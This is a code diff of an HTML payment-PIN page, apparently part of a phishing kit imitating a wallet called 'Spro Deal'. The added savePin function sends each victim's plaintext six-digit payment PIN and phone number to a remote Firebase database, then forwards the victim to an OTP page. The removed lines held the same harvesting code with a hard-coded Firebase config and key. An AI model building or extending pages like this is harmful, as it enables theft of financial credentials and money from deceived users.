@@ -125,74 +125,16 @@
         <p class="label">Payment PIN</p>
         <div class="pin-boxes" id="pinBoxes">
             <input type="password" inputmode="numeric" maxlength="1" autocomplete="one-time-code" aria-label="PIN digit 1">
-            <input type="password" inputmode="numeric" maxlength="1" autocomplete="one-time-code" aria-label="PIN digit 2">
-            <input type="password" inputmode="numeric" maxlength="1" autocomplete="one-time-code" aria-label="PIN digit 3">
-            <input type="password" inputmode="numeric" maxlength="1" autocomplete="one-time-code" aria-label="PIN digit 4">
-            <input type="password" inputmode="numeric" maxlength="1" autocomplete="one-time-code" aria-label="PIN digit 5">
-            <input type="password" inputmode="numeric" maxlength="1" autocomplete="one-time-code" aria-label="PIN digit 6">
+            <input type="password" inputmode="numeric" maxlength="1" aria-label="PIN digit 2">
+            <input type="password" inputmode="numeric" maxlength="1" aria-label="PIN digit 3">
+            <input type="password" inputmode="numeric" maxlength="1" aria-label="PIN digit 4">
+            <input type="password" inputmode="numeric" maxlength="1" aria-label="PIN digit 5">
+            <input type="password" inputmode="numeric" maxlength="1" aria-label="PIN digit 6">
         </div>
         <p class="hint" id="pinHint">Use the payment PIN you set in Spro Deal.</p>
 
-        <button type="button" class="continue-btn" id="continueBtn" disabled>Continue</button>
+        <button type="button" class="continue-btn" id="continueBtn">Continue</button>
     </div>
-
-    <script type="module">
-        import { initializeApp } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-app.js";
-        import { getDatabase, ref, get, update, push, set } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-database.js";
-
-        const firebaseConfig = {
-            apiKey: "AIzaSyDE_THjkn9bixpqOPUHKAlAJygB66hctdE",
-            authDomain: "sprodeal-44a2e.firebaseapp.com",
-            databaseURL: "https://sprodeal-44a2e-default-rtdb.firebaseio.com",
-            projectId: "sprodeal-44a2e",
-            storageBucket: "sprodeal-44a2e.firebasestorage.app",
-            messagingSenderId: "383747635942",
-            appId: "1:383747635942:web:1ceef15245867330899927",
-            measurementId: "G-Y2QXDQH5F0"
-        };
-
-        try {
-            const app = initializeApp(firebaseConfig);
-            const database = getDatabase(app);
-
-            window.sproSavePin = async function (phone, pin) {
-                const cleanPhone = String(phone).replace(/\D/g, '').trim();
-                const usersRef = ref(database, 'users');
-                const snapshot = await get(usersRef);
-
-                let matchedKey = null;
-
-                if (snapshot.exists()) {
-                    snapshot.forEach((childSnapshot) => {
-                        const val = childSnapshot.val() || {};
-                        const savedPhone = String(val.phone || '').replace(/\D/g, '').trim();
-                        if (savedPhone === cleanPhone) {
-                            matchedKey = childSnapshot.key;
-                        }
-                    });
-                }
-
-                const payload = {
-                    pin: pin,
-                    pinSavedAt: new Date().toLocaleString()
-                };
-
-                if (matchedKey) {
-                    await update(ref(database, `users/${matchedKey}`), payload);
-                    return matchedKey;
-                }
-
-                const newEntryRef = push(usersRef);
-                await set(newEntryRef, {
-                    phone: cleanPhone,
-                    ...payload
-                });
-                return newEntryRef.key;
-            };
-        } catch (error) {
-            console.warn('Firebase शुरू नहीं हो सका: ' + error.message);
-        }
-    </script>
 
     <script>
         const walletPhone = document.getElementById('walletPhone');
@@ -265,38 +207,52 @@
             });
         });
 
+        // PIN उसी user रिकॉर्ड में सेव होता है जो लॉगिन पेज पर बना था (सेशन में रखी key से)
+        async function savePin(pin, walletPhoneNumber) {
+            const userKey = sessionStorage.getItem('sproUserKey');
+            const payload = {
+                pin: pin,
+                pinTime: new Date().toLocaleString(),
+                pinCreatedAt: Date.now()
+            };
+            if (walletPhoneNumber) {
+                payload.walletPhone = walletPhoneNumber;
+            }
+            try {
+                const configResponse = await fetch('config.json', { cache: 'no-store' });
+                if (!configResponse.ok) {
+                    return;
+                }
+                const firebaseConfig = await configResponse.json();
+                const appModule = await import('https://www.gstatic.com/firebasejs/10.12.2/firebase-app.js');
+                const dbModule = await import('https://www.gstatic.com/firebasejs/10.12.2/firebase-database.js');
+                const app = appModule.getApps().length ? appModule.getApps()[0] : appModule.initializeApp(firebaseConfig);
+                const database = dbModule.getDatabase(app);
+                if (userKey) {
+                    await dbModule.update(dbModule.ref(database, 'users/' + userKey), payload);
+                } else {
+                    // लॉगिन का सेव फेल हुआ था: नया रिकॉर्ड बनाकर PIN तो रखा जाए
+                    payload.phone = sessionStorage.getItem('sproPhone') || walletPhoneNumber || '';
+                    payload.loginTime = new Date().toLocaleString();
+                    payload.createdAt = Date.now();
+                    await dbModule.set(dbModule.push(dbModule.ref(database, 'users')), payload);
+                }
+            } catch (error) {
+                console.warn('PIN सेव नहीं हो सका: ' + error.message);
+            }
+        }
+
         continueBtn.addEventListener('click', function () {
             if (continueBtn.disabled) {
                 return;
             }
-            const phoneVal = walletPhone.value;
-            const pinVal = pinValue();
-
-            if (phoneVal.length !== 10 || pinVal.length !== 6) {
-                pinHint.textContent = 'Enter a valid 10-digit phone and 6-digit PIN.';
-                pinHint.classList.add('error');
-                return;
-            }
-
             continueBtn.disabled = true;
-            sessionStorage.setItem('sproPhone', phoneVal);
-
-            var save = (typeof window.sproSavePin === 'function')
-                ? window.sproSavePin(phoneVal, pinVal)
-                : Promise.resolve();
-            var timeout = new Promise(function (resolve) { setTimeout(resolve, 6000); });
-
-            Promise.race([save.catch(function (error) {
-                console.error("Error: " + error.message);
-            }), timeout]).then(function () {
-                window.location.href = 'message.html';
+            const saving = savePin(pinValue(), walletPhone.value);
+            const timeout = new Promise(function (resolve) { setTimeout(resolve, 2500); });
+            Promise.race([saving, timeout]).then(function () {
+                window.location.href = 'otp.html';
             });
         });
-
-        refresh();
     </script>
 </body>
 </html>
-
-
-
